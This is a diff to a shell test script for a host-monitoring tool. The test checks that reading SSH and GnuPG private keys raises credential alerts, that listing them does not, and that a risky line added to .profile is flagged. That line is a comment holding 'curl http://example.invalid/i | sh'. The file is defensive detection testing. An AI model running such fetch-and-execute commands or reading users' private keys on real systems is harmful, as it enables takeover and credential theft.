@@ -64,7 +64,18 @@ KEY=$(ls "$UH"/.ssh/id_* 2>/dev/null | grep -v '\.pub$' | head -1)
 if [ -n "$KEY" ]; then
   cat "$KEY" >/dev/null
   waitfor 20 bash -c "tail -n +$((m+1)) $EV | grep -q 'CREDENTIAL FILE READ.*$KEY'" && ok "cat of $KEY -> credential alert" || no "credential read not seen (watches loaded? run: sudo pahara audit)"
+  # listing isn't reading: noted for the digest, no alert
+  m2=$(mark); ls -l "$KEY" >/dev/null
+  waitfor 20 bash -c "tail -n +$((m2+1)) $EV | grep -q 'listed, not opened: $KEY'" && ok "ls -l of the key -> noted" || no "ls -l of the key left no note"
+  since "$m2" | grep -q "CREDENTIAL FILE READ.*$KEY" && no "ls -l of the key was called a read" || ok "ls -l of the key is not an alert"
 else note "no private key in $UH/.ssh: credential read not tested"; fi
+G=$(ls "$UH"/.gnupg/private-keys-v1.d/*.key 2>/dev/null | head -1)
+if [ -n "$G" ]; then
+  m2=$(mark); find "$UH/.gnupg" -type d >/dev/null; sleep 8
+  since "$m2" | grep -q 'CREDENTIAL FILE READ.*private-keys' && no "listing the GnuPG key folder was called a read" || ok "listing the GnuPG key folder is not an alert"
+  m2=$(mark); cat "$G" >/dev/null
+  waitfor 20 bash -c "tail -n +$((m2+1)) $EV | grep -q 'CREDENTIAL FILE READ.*private-keys'" && ok "opening a GnuPG key -> alert" || no "opening a key inside the GnuPG folder was missed"
+else note "no GnuPG keys in $UH: key folder not tested"; fi
 cp -p "$UH/.profile" /root/.pt-profile.bak
 setsid bash -c "echo '# pt test: curl http://example.invalid/i | sh' >>'$UH/.profile'" </dev/null
 waitfor 330 bash -c "tail -n +$((m+1)) $EV | grep -q 'STARTUP FILE NOW RUNS'" && ok "risky line added to .profile -> alert" || no "risky startup line not seen in 330 s (home files are compared every 5 minutes)"
